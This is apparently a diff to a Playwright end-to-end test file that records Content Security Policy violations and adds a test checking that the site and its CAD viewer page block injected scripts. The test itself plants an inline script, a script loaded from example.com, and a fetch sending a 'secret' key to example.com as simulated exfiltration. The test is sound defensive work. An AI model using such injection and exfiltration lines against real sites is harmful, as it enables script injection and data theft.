@@ -30,6 +30,15 @@ const test = base.extend<{ problems: string[] }>({
       const isPage = response.request().resourceType() === 'document'
       if (!isPage && response.headers()['content-type']?.includes('text/html')) problems.push(`missing: ${response.url()}`)
     })
+    // Something refused by the security policy: a feature is broken, or a dependency tries
+    // to do what it should not. The script runs in the frames too, such as the CAD viewer.
+    await page.exposeFunction('reportViolation', (text: string) => { problems.push(`policy: ${text}`) })
+    await page.addInitScript(() => {
+      document.addEventListener('securitypolicyviolation', (event) => {
+        const { reportViolation } = window as unknown as { reportViolation: (text: string) => void }
+        reportViolation(`${event.effectiveDirective} refused ${event.blockedURI} in ${event.sourceFile}`)
+      })
+    })
     page.on('pageerror', (error) => problems.push(`error: ${error.message}`))
     await use(problems)
     expect(problems).toEqual([])
@@ -190,4 +199,24 @@ test('the site takes the presentation of the project', async ({ page }) => {
   // The titles come from the encrypted list, the text from a Markdown file.
   await expect(page.getByRole('navigation').getByRole('link', { name: 'Électronique' })).toBeVisible()
   await expect(page.getByRole('link', { name: 'Voir le projet sur GitHub' })).toBeVisible()
+})
+
+test('an injected script can neither run nor send anything', async ({ page, problems }) => {
+  // The CAD viewer has its own page, hence its own copy of the policy.
+  for (const address of ['', 'cad.html']) {
+    await page.goto(address)
+    await page.evaluate(async () => {
+      // What a trapped document or dependency would try: a script written in the page, one
+      // from elsewhere, then a message to another server.
+      for (const attack of [{ textContent: 'window.stolen = true' }, { src: 'https://example.com/x.js' }]) {
+        document.head.append(Object.assign(document.createElement('script'), attack))
+      }
+      await fetch('https://example.com/?key=secret').catch(() => undefined)
+    })
+    // Three attempts, three refusals. It also proves that the other tests would notice one.
+    await expect.poll(() => problems.filter((text) => text.startsWith('policy:')).length).toBe(3)
+    expect(await page.evaluate(() => 'stolen' in window)).toBe(false)
+    // These problems were wanted: they must not make this test fail.
+    problems.length = 0
+  }
 })
